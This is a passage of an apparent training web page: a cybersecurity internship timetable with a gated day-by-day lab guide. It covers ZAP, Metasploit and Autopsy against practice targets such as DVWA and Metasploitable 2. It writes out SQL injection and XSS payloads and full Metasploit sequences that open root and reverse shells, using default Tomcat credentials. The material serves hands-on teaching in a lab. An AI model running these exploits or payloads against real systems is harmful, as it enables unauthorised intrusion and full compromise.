+<li>In ZAP's Sites tree, right-click the DVWA site → <code>Attack → Active Scan</code> → leave <b>Default Policy</b> selected → <code>Start Scan</code>.</li>
+<li>Watch the <b>Alerts</b> tab fill with real findings, such as <code>SQL Injection</code> and <code>Cross Site Scripting (Reflected)</code>. Click one to see ZAP's exact request and the evidence.</li>
+<li>Confirm the SQL injection yourself: open DVWA's <b>SQL Injection</b> page and enter <code>%' OR '1'='1</code> in the User ID box — it should return every user instead of one.</li>
+<li>Confirm the XSS yourself: open DVWA's <b>XSS (Reflected)</b> page and enter <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> — a JavaScript alert box should pop up.</li>
+<li>Try the Fuzzer: right-click a request in the <b>History</b> tab → <code>Attack → Fuzz</code>, add the built-in payload list <code>SQL Injection</code>, start, and look for a very different response length or a 500 error.</li>
+<li>Generate your evidence file: <code>Report → Generate Report</code> → HTML → save into <code>~/internship/day8</code>.</li>
+</ol>
+<div class="tip"><b>Note:</b> reset DVWA's security level back to <code>high</code> after practice if you're sharing the VM, so later students start from the same guided state.</div>
+</div></details>
+
+<details class="gday" style="--c:#dc2626"><summary>Day 9 <span class="tg">Metasploit Basics</span></summary><div class="gbody">
+<h4>Objective</h4><p>Get comfortable navigating msfconsole and storing scan results in its database.</p>
+<h4>Steps</h4>
+<ol>
+<li>Set up the database the first time only: <code>sudo msfdb init</code></li>
+<li>Launch the console: <code>msfconsole</code> (gives you the <code>msf6 &gt;</code> prompt).</li>
+<li>Check the database connected: <code>db_status</code> → should say <code>connected to msf</code>.</li>
+<li>Create a workspace to keep this engagement separate: <code>workspace -a internship-day9</code></li>
+<li>Scan from inside msfconsole, saving results automatically: <code>db_nmap -sV &lt;target-ip&gt;</code></li>
+<li>List what it found: <code>hosts</code> and <code>services</code></li>
+<li>Search for a module matching Day 4's findings: <code>search vsftpd</code> — you should see <code>exploit/unix/ftp/vsftpd_234_backdoor</code> listed.</li>
+<li>Try a built-in scanner module: <code>use auxiliary/scanner/portscan/tcp</code> → <code>show options</code> → <code>set RHOSTS &lt;target-ip&gt;</code> → <code>run</code></li>
+</ol>
+<div class="out">msf6 > db_status
+[*] Connected to msf. Connection type: postgresql.
+msf6 > search vsftpd
+   0  exploit/unix/ftp/vsftpd_234_backdoor   2011-07-03   excellent</div>
+</div></details>
+
+<details class="gday" style="--c:#dc2626"><summary>Day 10 <span class="tg">Exploitation</span></summary><div class="gbody">
+<h4>Objective</h4><p>Turn the last two days' findings into an actual shell on the target — the core "hacking" day.</p>
+<h4>Steps</h4>
+<ol>
+<li><b>Exploit 1 — vsftpd backdoor:</b> <code>use exploit/unix/ftp/vsftpd_234_backdoor</code> → <code>set RHOSTS &lt;target-ip&gt;</code> → <code>run</code>. Needs no payload; opens a root shell directly in about 30 seconds. Confirm with <code>id</code> → should show <code>uid=0(root)</code>. Type <code>exit</code> to leave.</li>
+<li><b>Exploit 2 — Samba usermap script:</b> <code>use exploit/multi/samba/usermap_script</code> → <code>set RHOSTS &lt;target-ip&gt;</code> → <code>set payload cmd/unix/reverse</code> → <code>set LHOST &lt;your-kali-ip&gt;</code> (from Day 2's <code>ip a</code>) → <code>run</code>. Confirm with <code>whoami</code> → <code>root</code>.</li>
+<li><b>Exploit 3 — Meterpreter via Tomcat:</b> Metasploitable2 runs Tomcat manager on port 8180 with default credentials <code>tomcat / s3cret</code>. Run: <code>use exploit/multi/http/tomcat_mgr_upload</code> → <code>set RHOSTS &lt;target-ip&gt;</code> → <code>set RPORT 8180</code> → <code>set HttpUsername tomcat</code> → <code>set HttpPassword s3cret</code> → <code>set payload java/meterpreter/reverse_tcp</code> → <code>set LHOST &lt;your-kali-ip&gt;</code> → <code>run</code></li>
+<li>Once you see <code>meterpreter &gt;</code>, explore: <code>sysinfo</code>, <code>getuid</code>, <code>ls</code>, and <code>shell</code> (drops to a normal shell; type <code>exit</code> to return to meterpreter).</li>
+<li>Screenshot each successful shell/meterpreter prompt — these three are your core evidence for the project report.</li>
+</ol>
+<div class="tip"><b>If an exploit fails:</b> re-check <code>show options</code> for any field marked "Required: yes" that's still empty, and make sure <code>&lt;your-kali-ip&gt;</code> is on the same host-only network as the target, not your NAT IP.</div>
+</div></details>
+
+<details class="gday" style="--c:#7c3aed"><summary>Day 11 <span class="tg">Autopsy Setup</span></summary><div class="gbody">
+<h4>Objective</h4><p>Load a disk image into Autopsy and run your first ingest.</p>
+<h4>Steps</h4>
+<ol>
+<li>Autopsy 4.x is built and tested mainly for Windows. The simplest reliable path: install Autopsy on your host machine or a Windows VM from autopsy.com, and use Kali only to produce or hold evidence (e.g. image a USB drive with <code>sudo dd if=/dev/sdb of=~/evidence.dd bs=4M status=progress</code>). If your mentor specifically wants it running inside Kali, install Java first — <code>sudo apt install default-jre</code> — then download and extract the Linux build from Autopsy's GitHub releases and run <code>./bin/autopsy</code>.</li>
+<li>Download a small practice image (well under 1 GB) from a public teaching source such as digitalcorpora.org or cfreds.nist.gov.</li>
+<li>Open Autopsy → <code>New Case</code> → enter a case name like <code>Day11-Practice</code>, a case number, and your name as examiner → <code>Finish</code>.</li>
+<li><code>Add Data Source</code> → <code>Disk Image or VM File</code> → browse to the image → <code>Next</code>.</li>
+<li>On the ingest modules screen, tick at least <code>Hash Lookup</code>, <code>File Type Identification</code>, and <code>Recent Activity</code> → <code>Finish</code>.</li>
+<li>Wait for the progress bar bottom-right to finish, then expand the <b>Data Sources</b> tree on the left to browse the image's files directly.</li>
+</ol>
+<div class="tip"><b>Chain of custody:</b> note the exact date/time and the file's hash (shown under the data source's properties) the moment you add it — this is what "chain of custody" means in a real investigation.</div>
+</div></details>
+
+<details class="gday" style="--c:#7c3aed"><summary>Day 12 <span class="tg">Autopsy Analysis</span></summary><div class="gbody">
+<h4>Objective</h4><p>Find evidence inside the image and produce a final report.</p>
+<h4>Steps</h4>
+<ol>
+<li>Use the keyword search box (top right) to search for a term like <code>password</code> or <code>confidential</code> — every matching file is listed with the exact hit highlighted.</li>
+<li>Open <code>Results → Extracted Content → Deleted Files</code> to see files the system tried to remove but Autopsy recovered.</li>
+<li>Open <code>Results → Extracted Content → Web History</code> (populated by Recent Activity) to see any browser history found in the image.</li>
+<li>Right-click any file you consider evidence → <code>Tag File</code> → create a tag such as <code>Evidence</code> — tagged items are easy to pull into your final report.</li>
+<li>Open <code>Tools → Timeline</code> to see every file's created/modified/accessed events plotted over time; zoom in around any date that looks suspicious.</li>
+<li>Generate the final report: <code>Tools → Generate Report</code> → <code>HTML</code> → include your tagged results → <code>Finish</code>. Open the generated folder's <code>report.html</code> in a browser to review it.</li>
+</ol>
+<div class="tip"><b>For your notes:</b> a good forensics write-up states what you searched for, what you found, and exactly where (path + timestamp) — write these three things down per tagged item as you go, not at the end.</div>
+</div></details>
+
+</div>
+</div>
+<script>
+const T={L:['Linux Terminal','#16a34a'],N:['Nmap','#2563eb'],W:['Wireshark','#0891b2'],Z:['OWASP ZAP','#ea580c'],M:['Metasploit','#dc2626'],A:['Autopsy','#7c3aed'],R:['Revision','#ca8a04'],P:['Major Project','#db2777'],C:['Career Kit','#0d9488']};
+const WK=[['Week 1','Linux, Nmap, and the start of Wireshark'],['Week 2','Wireshark, OWASP ZAP, and Metasploit'],['Week 3','Autopsy, revision, and project start'],['Week 4','Project build, then CV, GitHub, portfolio, and LinkedIn']];
+const D=[
+['L','Linux Basics and Navigation',['Install Kali in VirtualBox and set up the lab','Filesystem layout: /etc, /var, /home, /tmp','pwd, ls, cd, mkdir, cp, mv, rm, touch','cat, less, head, tail, man and --help'],'Build a folder tree for your internship notes using only the terminal.',[['Linux Journey','https://linuxjourney.com/'],['TryHackMe: Linux Fundamentals 1','https://tryhackme.com/room/linuxfundamentalspart1'],['Kali Docs','https://www.kali.org/docs/']]],
+['L','Permissions, Processes, Networking and Bash',['chmod, chown, users, sudo','ps, top, kill, jobs','grep, find, awk, sed, pipes, redirection','ip, ss, ping, curl, apt','Write a simple bash script'],'Finish OverTheWire Bandit levels 0 to 10 and write a script that pings a list of IPs.',[['OverTheWire Bandit','https://overthewire.org/wargames/bandit/'],['Explainshell','https://explainshell.com/'],['Bash Manual','https://www.gnu.org/software/bash/manual/bash.html']]],
+['N','Nmap Fundamentals',['What scanning is and the legal rules','Host discovery with -sn','Port states: open, closed, filtered','Scan types: -sS, -sT, -sU, plus -p and -F','Save output with -oN and -oX'],'Scan scanme.nmap.org and your Metasploitable VM, then record the open ports in a table.',[['Nmap Reference Guide','https://nmap.org/book/man.html'],['Nmap Network Scanning book','https://nmap.org/book/'],['TryHackMe: Nmap','https://tryhackme.com/room/furthernmap']]],
+['N','Nmap Advanced and NSE Scripts',['Service and version detection: -sV','OS detection: -O and aggressive scan: -A','Timing templates -T0 to -T5','NSE scripts: default, vuln, safe','Firewall evasion basics: -Pn, -f, decoys'],'Run a full recon on Metasploitable 2 and write up 5 findings with the commands used.',[['NSE Script Docs','https://nmap.org/nsedoc/'],['Port Scanning Techniques','https://nmap.org/book/man-port-scanning-techniques.html'],['scanme.nmap.org','http://scanme.nmap.org/']]],
+['W','Wireshark Basics',['Interface tour and choosing a capture interface','Capture filters vs display filters','Packet anatomy: Ethernet, IP, TCP, UDP','Colouring rules and Follow TCP Stream'],'Capture your own ping, DNS, and HTTP traffic, then label each protocol layer.',[['Wireshark User Guide','https://www.wireshark.org/docs/wsug_html_chunked/'],['Display Filter Reference','https://www.wireshark.org/docs/dfref/'],['TryHackMe: Wireshark','https://tryhackme.com/room/wireshark']]],
+['W','Traffic Analysis and Threat Hunting',['TCP three-way handshake and teardown','DNS and HTTP analysis, plain text credentials','Statistics: Conversations, Protocol Hierarchy','Export objects and spot a port scan'],'Capture an Nmap scan against your lab, then analyse a pcap exercise from malware-traffic-analysis.net.',[['Sample Captures','https://wiki.wireshark.org/SampleCaptures'],['Malware Traffic Analysis','https://www.malware-traffic-analysis.net/'],['Wireshark Docs','https://www.wireshark.org/docs/']]],
+['Z','ZAP Setup and Passive Scanning',['OWASP Top 10 overview','Install ZAP and set up the browser proxy','Run Juice Shop or DVWA as the target','Sites tree, Spider, and AJAX Spider'],'Spider Juice Shop and list 5 passive alerts with risk levels.',[['ZAP Getting Started','https://www.zaproxy.org/getting-started/'],['OWASP Top 10','https://owasp.org/www-project-top-ten/'],['OWASP Juice Shop','https://owasp.org/www-project-juice-shop/']]],
+['Z','Active Scan, Fuzzing and Reports',['Active scan and scan policies','Alert risk and confidence levels','Fuzzer and Manual Request Editor','Export an HTML or PDF report'],'Active-scan DVWA on low security, exploit one SQL injection and one XSS, then export the report.',[['ZAP Docs','https://www.zaproxy.org/docs/'],['DVWA on GitHub','https://github.com/digininja/DVWA'],['PortSwigger Web Security Academy','https://portswigger.net/web-security']]],
+['M','Metasploit Basics',['Framework layout: exploits, payloads, auxiliary, post','msfconsole: search, use, show options, set, run','Database setup, workspaces, db_nmap','Auxiliary scanners'],'Run db_nmap on Metasploitable 2 and list its services from inside msfconsole.',[['Metasploit Docs','https://docs.metasploit.com/'],['Metasploit Unleashed','https://www.offsec.com/metasploit-unleashed/'],['Metasploitable 2 Guide','https://docs.rapid7.com/metasploit/metasploitable-2/']]],
+['M','Exploitation, Payloads and Meterpreter',['Exploit vs payload, reverse vs bind shell','Handlers and exploit/multi/handler','vsftpd 2.3.4 and Samba usermap_script','Meterpreter basics and msfvenom intro'],'Get a shell on Metasploitable 2 with two different exploits and document each step with screenshots.',[['Metasploit Unleashed','https://www.offsec.com/metasploit-unleashed/'],['TryHackMe: Metasploit','https://tryhackme.com/room/rpmetasploit'],['Metasploitable 2 Guide','https://docs.rapid7.com/metasploit/metasploitable-2/']]],
+['A','Autopsy: Cases and Data Sources',['What digital forensics is and chain of custody','Disk images: dd and E01','Create a case and add a data source','Ingest modules and hash lookup'],'Download a sample disk image, create a case, and run the default ingest modules.',[['Autopsy Home','https://www.autopsy.com/'],['Autopsy User Docs','https://sleuthkit.org/autopsy/docs/user-docs/latest/'],['NIST CFReDS Images','https://cfreds.nist.gov/']]],
+['A','Autopsy Analysis and Timeline',['Keyword search and file type views','Deleted files and file carving','Web history and recent documents','Timeline, tagging, and the final report'],'Find deleted files and browser history in the sample image and export an HTML report.',[['Autopsy Training','https://www.autopsy.com/support/training/'],['Digital Corpora','https://digitalcorpora.org/'],['Sleuth Kit Docs','https://sleuthkit.org/autopsy/docs/user-docs/latest/']]],
+['R','Revision and Mini Capstone',['Recap all six tools using your own notes','Chain the workflow: Nmap, Metasploit, Wireshark, Autopsy','Self quiz: one command per tool from memory'],'Run an end-to-end mini engagement on your lab and write a one-page summary.',[['PTES Standard','http://www.pentest-standard.org/'],['TryHackMe','https://tryhackme.com/'],['Cyber Security Roadmap','https://roadmap.sh/cyber-security']]],
+['P','Project Kickoff and Planning',['Pick an idea: VAPT of a lab target, network forensics case, or mini SOC lab','Define scope and rules of engagement','Choose a method: PTES or OWASP WSTG','Create the GitHub repo and a folder plan'],'Submit a one-page proposal with scope, tools per phase, and a 4-day plan.',[['OWASP Testing Guide','https://owasp.org/www-project-web-security-testing-guide/'],['PTES Standard','http://www.pentest-standard.org/'],['GitHub Quickstart','https://docs.github.com/en/get-started/start-your-journey/hello-world']]],
+['P','Project Build I: Recon and Scanning',['Nmap discovery and service scans','ZAP scan on the web target','Evidence folder with screenshots and logs','Draft the Findings table'],'Finish all scanning and commit raw outputs and notes to the repo.',[['Nmap Reference Guide','https://nmap.org/book/man.html'],['ZAP Docs','https://www.zaproxy.org/docs/'],['OWASP Testing Guide','https://owasp.org/www-project-web-security-testing-guide/']]],
+['P','Project Build II: Exploitation and Analysis',['Exploit confirmed weaknesses with Metasploit','Capture the attack traffic in Wireshark','Rate each finding by severity with CVSS','Write a fix for each finding'],'Complete the exploitation phase and add the severity table to the repo.',[['Metasploit Docs','https://docs.metasploit.com/'],['CVSS Calculator','https://www.first.org/cvss/calculator/3.1'],['CVE Details','https://www.cvedetails.com/']]],
+['P','Project Build III: Forensics, Report and Demo',['Examine evidence in Autopsy','Report: summary, method, findings, fixes','Slides and a 5-minute demo recording','Push the final report and README'],'Publish the report, run a demo, and take feedback from your mentor.',[['Autopsy User Docs','https://sleuthkit.org/autopsy/docs/user-docs/latest/'],['PTES Reporting','http://www.pentest-standard.org/index.php/Reporting'],['Canva Presentations','https://www.canva.com/presentations/']]],
+['C','Professional CV and GitHub Profile',['One-page ATS friendly CV','Skills section: six tools, lab setup, project','Project bullets: action plus result','GitHub profile README, pinned repos, clean commits'],'Finish the CV as a PDF and publish your profile README with the project pinned.',[['Reactive Resume','https://rxresu.me/'],['Profile README Guide','https://docs.github.com/en/account-and-profile/setting-up-and-managing-your-github-profile/customizing-your-profile/managing-your-profile-readme'],['readme.so','https://readme.so/']]],
+['C','Portfolio Website',['Pages: About, Skills, Project case study, Contact','Host free on GitHub Pages','Turn the project report into a case study','Add links to GitHub, LinkedIn, and CV'],'Publish your portfolio at username.github.io and test it on your phone.',[['GitHub Pages Quickstart','https://docs.github.com/en/pages/quickstart'],['GitHub Pages','https://pages.github.com/'],['Shields.io Badges','https://shields.io/']]],
+['C','LinkedIn and Final Showcase',['Headline, About, Featured, and Skills','Share the project post with a short story and demo','Connect with mentors, peers, and recruiters','Final presentation and feedback'],'Present the project and all four career assets, then complete the peer review.',[['LinkedIn Help','https://www.linkedin.com/help/linkedin'],['LinkedIn Learning','https://www.linkedin.com/learning/'],['Cyber Security Roadmap','https://roadmap.sh/cyber-security']]]
+];
+const X=[
+['Linux Tutorial by Ryan|https://ryanstutorials.net/linuxtutorial/;Linux Command Handbook|https://www.freecodecamp.org/news/the-linux-commands-handbook/;The Linux Command Line (free book)|https://linuxcommand.org/tlcl.php;Kali on VirtualBox|https://www.kali.org/docs/virtualization/install-virtualbox-guest-vm/;Linux man pages|https://man7.org/linux/man-pages/','Linux commands for beginners'],
+['TryHackMe: Linux Fundamentals 2|https://tryhackme.com/room/linuxfundamentalspart2;TryHackMe: Linux Fundamentals 3|https://tryhackme.com/room/linuxfundamentalspart3;SS64 Bash Reference|https://ss64.com/bash/;Shell Scripting Tutorial|https://www.shellscript.sh/;Advanced Bash Scripting Guide|https://tldp.org/LDP/abs/html/','Bash scripting for beginners'],
+['Download Nmap|https://nmap.org/download.html;Host Discovery|https://nmap.org/book/man-host-discovery.html;Nmap Output Formats|https://nmap.org/book/man-output.html;Nmap Cheat Sheet|https://www.stationx.net/nmap-cheat-sheet/;TryHackMe: Nmap|https://tryhackme.com/room/nmap01','Nmap tutorial for beginners'],
+['Version Detection|https://nmap.org/book/man-version-detection.html;OS Detection|https://nmap.org/book/man-os-detection.html;Timing and Performance|https://nmap.org/book/man-performance.html;Nmap Scripting Engine|https://nmap.org/book/nse.html;Firewall and IDS Evasion|https://nmap.org/book/man-bypass-firewalls-ids.html','Nmap NSE scripts tutorial'],
+['Download Wireshark|https://www.wireshark.org/download.html;Capture Filters|https://wiki.wireshark.org/CaptureFilters;Display Filters|https://wiki.wireshark.org/DisplayFilters;Working with Captured Packets|https://www.wireshark.org/docs/wsug_html_chunked/ChapterWork.html;Wireshark Cheat Sheet|https://www.stationx.net/wireshark-cheat-sheet/;TryHackMe: Wireshark Basics|https://tryhackme.com/room/wiresharkthebasics','Wireshark tutorial for beginners'],
+['TryHackMe: Packet Operations|https://tryhackme.com/room/wiresharkpacketoperations;TryHackMe: Traffic Analysis|https://tryhackme.com/room/wiresharktrafficanalysis;Wireshark Statistics|https://www.wireshark.org/docs/wsug_html_chunked/ChapterStatistics.html;Training Exercises|https://www.malware-traffic-analysis.net/training-exercises.html;Wireshark Protocols Wiki|https://wiki.wireshark.org/Protocols','Wireshark packet analysis'],
+['Download ZAP|https://www.zaproxy.org/download/;ZAP Desktop Docs|https://www.zaproxy.org/docs/desktop/start/;Juice Shop on GitHub|https://github.com/juice-shop/juice-shop;Pwning OWASP Juice Shop (free book)|https://pwning.owasp-juice.shop/;TryHackMe: OWASP Top 10|https://tryhackme.com/room/owasptop10','OWASP ZAP tutorial'],
+['OWASP: SQL Injection|https://owasp.org/www-community/attacks/SQL_Injection;OWASP: Cross Site Scripting|https://owasp.org/www-community/attacks/xss/;PortSwigger: SQL Injection|https://portswigger.net/web-security/sql-injection;PortSwigger: XSS|https://portswigger.net/web-security/cross-site-scripting;ZAP FAQ|https://www.zaproxy.org/faq/;OWASP Cheat Sheets|https://cheatsheetseries.owasp.org/','ZAP active scan DVWA'],
+['Metasploit Home|https://www.metasploit.com/;Metasploit on Kali|https://www.kali.org/tools/metasploit-framework/;Metasploit on GitHub|https://github.com/rapid7/metasploit-framework;TryHackMe: Metasploit Intro|https://tryhackme.com/room/metasploitintro;TryHackMe: Metasploit Exploitation|https://tryhackme.com/room/metasploitexploitation;Rapid7 Exploit Database|https://www.rapid7.com/db/','Metasploit tutorial for beginners'],
+['TryHackMe: Meterpreter|https://tryhackme.com/room/metasploitmeterpreter;Exploit-DB|https://www.exploit-db.com/;NVD Vulnerability Database|https://nvd.nist.gov/;Download Metasploitable|https://sourceforge.net/projects/metasploitable/;Reverse Shell Generator|https://www.revshells.com/','Metasploit Metasploitable 2 exploitation'],
+['Autopsy Releases|https://github.com/sleuthkit/autopsy/releases;The Sleuth Kit|https://www.sleuthkit.org/;TryHackMe: Autopsy|https://tryhackme.com/room/autopsy2ze0;CyberDefenders Labs|https://www.cyberdefenders.org/;Sleuth Kit Wiki|https://wiki.sleuthkit.org/','Autopsy digital forensics tutorial'],
+['Autopsy Download|https://www.autopsy.com/download/;DFIR Training|https://dfir.training/;The DFIR Report|https://thedfirreport.com/;CyberDefenders Challenges|https://www.cyberdefenders.org/blueteam-ctf-challenges/;Sleuth Kit Wiki|https://wiki.sleuthkit.org/','Autopsy keyword search timeline'],
+['TryHackMe: Jr Penetration Tester|https://tryhackme.com/path/outline/jrpenetrationtester;HackTheBox Academy|https://academy.hackthebox.com/;VulnHub|https://www.vulnhub.com/;MITRE ATT&CK|https://attack.mitre.org/;OverTheWire Wargames|https://overthewire.org/wargames/','Kali Linux penetration testing workflow'],
+['Juice Shop on GitHub|https://github.com/juice-shop/juice-shop;VulnHub Machines|https://www.vulnhub.com/;MITRE ATT&CK|https://attack.mitre.org/;NIST Cybersecurity Framework|https://www.nist.gov/cyberframework;Markdown Guide|https://www.markdownguide.org/','Cybersecurity project ideas for students'],
+['ZAP Automation|https://www.zaproxy.org/docs/automate/;OWASP WSTG on GitHub|https://github.com/OWASP/wstg;Nmap Output Formats|https://nmap.org/book/man-output.html;Markdown Cheat Sheet|https://www.markdownguide.org/cheat-sheet/;PayloadsAllTheThings|https://github.com/swisskyrepo/PayloadsAllTheThings','Vulnerability assessment walkthrough'],
+['CVSS Overview|https://www.first.org/cvss/;NVD CVSS Calculator|https://nvd.nist.gov/vuln-metrics/cvss/v3-calculator;CWE Weakness List|https://cwe.mitre.org/;Exploit-DB|https://www.exploit-db.com/;OWASP Cheat Sheets|https://cheatsheetseries.owasp.org/','CVSS scoring explained'],
+['TCM Sample Pentest Report|https://github.com/hmaverickadams/TCM-Security-Sample-Pentest-Report;Public Pentest Reports|https://github.com/juliocesarfort/public-pentesting-reports;OBS Studio (screen recording)|https://obsproject.com/;Make a README|https://www.makeareadme.com/;Markdown Guide|https://www.markdownguide.org/','How to write a penetration test report'],
+['Awesome Profile READMEs|https://github.com/abhisheknaiidu/awesome-github-profile-readme;GitHub Skills|https://skills.github.com/;Overleaf CV Templates|https://www.overleaf.com/latex/templates/tagged/cv;Novoresume|https://novoresume.com/;Conventional Commits|https://www.conventionalcommits.org/','Cybersecurity fresher resume'],
+['MDN Web Dev Basics|https://developer.mozilla.org/en-US/docs/Learn_web_development;web.dev Learn|https://web.dev/learn;Netlify|https://www.netlify.com/;Vercel|https://vercel.com/;Google Fonts|https://fonts.google.com/;Portfolio Examples on GitHub|https://github.com/topics/portfolio-website','Cybersecurity portfolio website'],
+['Internshala|https://internshala.com/;LinkedIn Jobs|https://www.linkedin.com/jobs/;ISC2 Certified in Cybersecurity|https://www.isc2.org/certifications/cc;CompTIA Security+|https://www.comptia.org/certifications/security;Canva LinkedIn Banners|https://www.canva.com/linkedin-banners/','LinkedIn profile for cybersecurity freshers']
+];
+function more(i){const x=X[i],q=x[1],a=x[0].split(';').map(p=>p.split('|')).concat([['YouTube: '+q,'https://www.youtube.com/results?search_query='+encodeURIComponent(q)]]);return `<details class="more"><summary>More references (${a.length})</summary><div class="refs">${a.map(r=>`<a href="${r[1]}" target="_blank" rel="noopener">${r[0]}</a>`).join('')}</div></details>`}
+let S={},F='all';
+try{S=JSON.parse(localStorage.getItem('msdc-cyber')||'{}')}catch(e){}
+const $=id=>document.getElementById(id);
+const W=['Mon','Tue','Wed','Thu','Fri'];
+$('route').innerHTML=Object.keys(T).map(k=>`<span style="--c:${T[k][1]}">${T[k][0]}</span>`).join('');
+$('chips').innerHTML=[['all','All days','#0f4c9a'],...Object.keys(T).map(k=>[k,T[k][0],T[k][1]])].map(c=>`<button data-k="${c[0]}" style="--c:${c[2]}">${c[1]}</button>`).join('');
+$('chips').onclick=e=>{if(e.target.dataset.k){F=e.target.dataset.k;draw()}};
+function toggle(n,v){S[n]=v;try{localStorage.setItem('msdc-cyber',JSON.stringify(S))}catch(e){}draw()}
+function draw(){
+ const done=D.filter((_,i)=>S[i]).length;
+ $('bar').innerHTML=D.map((d,i)=>`<a href="#d${i+1}" title="Day ${i+1}: ${d[1]}" class="${S[i]?'on':''}" style="--c:${T[d[0]][1]}"></a>`).join('');
+ $('stat').textContent=`${done} of ${D.length} days complete`;
+ document.querySelectorAll('#chips button').forEach(b=>b.classList.toggle('on',b.dataset.k===F));
+ let h='';
+ WK.forEach((w,wi)=>{
+  const cards=D.map((d,i)=>[d,i]).filter(([d,i])=>Math.floor(i/5)===wi&&(F==='all'||d[0]===F));
+  if(!cards.length)return;
+  h+=`<h2 class="wk">${w[0]}<small>${w[1]}</small></h2><div class="grid">`;
+  cards.forEach(([d,i])=>{
+   h+=`<article class="card${S[i]?' done':''}" id="d${i+1}" style="--c:${T[d[0]][1]}"><div class="top"><div class="dn"><small>${W[i%5]}</small>Day ${i+1}</div><span class="tag">${T[d[0]][0]}</span></div><h3>${d[1]}</h3><ul>${d[2].map(t=>`<li>${t}</li>`).join('')}</ul><div class="lab"><b>Hands-on:</b> ${d[3]}</div><div class="refs">${d[4].map(r=>`<a href="${r[1]}" target="_blank" rel="noopener">${r[0]}</a>`).join('')}</div>${more(i)}<label class="chk"><input type="checkbox" ${S[i]?'checked':''} onchange="toggle(${i},this.checked)">Mark day complete</label></article>`;
+  });
+  h+='</div>';
+ });
+ $('days').innerHTML=h;
+}
+draw();
+function gateShow(){$('ovl').classList.add('on');$('codein').value='';$('err').textContent='';setTimeout(()=>$('codein').focus(),50)}
+function gateHide(){$('ovl').classList.remove('on')}
+function gateCheck(){
+ if($('codein').value.trim()==='2026'){
+  gateHide();
+  document.querySelector('header').style.display='none';
+  document.querySelector('main.wrap').style.display='none';
+  document.querySelector('.gatebtn').style.display='none';
+  $('guide').classList.add('on');
+  window.scrollTo(0,0);
+ } else {
+  $('err').textContent='Incorrect code. Try again.';
+ }
+}
+function backToTimetable(){
+ $('guide').classList.remove('on');
+ document.querySelector('header').style.display='';
+ document.querySelector('main.wrap').style.display='';
+ document.querySelector('.gatebtn').style.display='';
+ window.scrollTo(0,0);
+}
+</script>
+</body>
+</html>
